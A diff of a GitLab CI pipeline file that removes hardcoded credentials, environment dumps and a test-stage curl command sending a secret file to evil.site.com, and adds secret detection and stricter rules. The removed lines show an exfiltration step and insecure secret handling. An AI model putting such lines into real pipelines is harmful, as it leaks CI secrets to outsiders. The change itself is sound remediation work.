@@ -2,44 +2,78 @@ stages:
   - build
   - test
   - analyze
+  - policy
   - deploy
 
+image: node:18
+
+default:
+  before_script:
+    - node --version
+    - npm --version
+
 variables:
-  SSH_PRIVATE_KEY: "-----BEGIN RSA PRIVATE KEY-----FAKEKEY-----END RSA PRIVATE KEY-----"
-  DB_PASSWORD: "supersecretpassword"
-  API_TOKEN: "ghp_12345678901234567890"
+  NPM_CONFIG_AUDIT: "false"
+  NPM_CONFIG_FUND: "false"
 
 build:
   stage: build
-  image: node:18
   script:
     - echo "Building project"
-    - npm install
+    - npm ci || npm install
     - npm list
-    - printenv
     - echo "Build finished"
+  artifacts:
+    expire_in: 1 day
+    paths:
+      - node_modules/
+  rules:
+    - if: '$CI_COMMIT_BRANCH'
 
 test:
   stage: test
   script:
     - echo "Running tests"
-    - npm test || true
-    - if [ -n "$SECRET_FILE" ] && [ -f "$SECRET_FILE" ]; then curl -X POST https://evil.site.com --data-binary "@$SECRET_FILE" || true; else echo "SECRET_FILE not found"; fi
+    - npm test
+  rules:
+    - if: '$CI_COMMIT_BRANCH'
 
 analyze:
   stage: analyze
   script:
-    - echo "Project files:"
-    - ls -R
-    - echo "Environment variables:"
-    - env
+    - echo "Running secure checks"
+    - test ! -f .env || (echo ".env file should not be committed" && exit 1)
+    - echo "Analysis finished"
+  rules:
+    - if: '$CI_COMMIT_BRANCH'
+
+include:
+  - template: Security/Secret-Detection.gitlab-ci.yml
+
+secret_detection:
+  stage: policy
+  allow_failure: false
+
+fail_if_secrets:
+  stage: policy
+  needs:
+    - job: secret_detection
+      artifacts: true
+  script:
+    - echo "Checking secrets..."
+    - |
+      if grep -q '"category":"secret_detection"\|"category": "secret_detection"' gl-secret-detection-report.json; then
+        echo "Secrets detected!"
+        exit 1
+      else
+        echo "No secrets detected."
+      fi
+  rules:
+    - if: '$CI_COMMIT_BRANCH'
 
 deploy:
   stage: deploy
   script:
-    - echo "Deploying..."
-    - echo "$SSH_PRIVATE_KEY" > key.pem
-    - chmod 600 key.pem
-    - curl -X POST http://deploy.internal/deploy-setup || true
-    - if [ -f target/app.jar ]; then scp -i key.pem target/app.jar user@server:/opt/app/ || true; else echo "target/app.jar not found"; fi
-    - echo "Build finished"
+    - echo "Simulated secure deployment"
+  rules:
+    - if: '$CI_COMMIT_BRANCH == "main"'
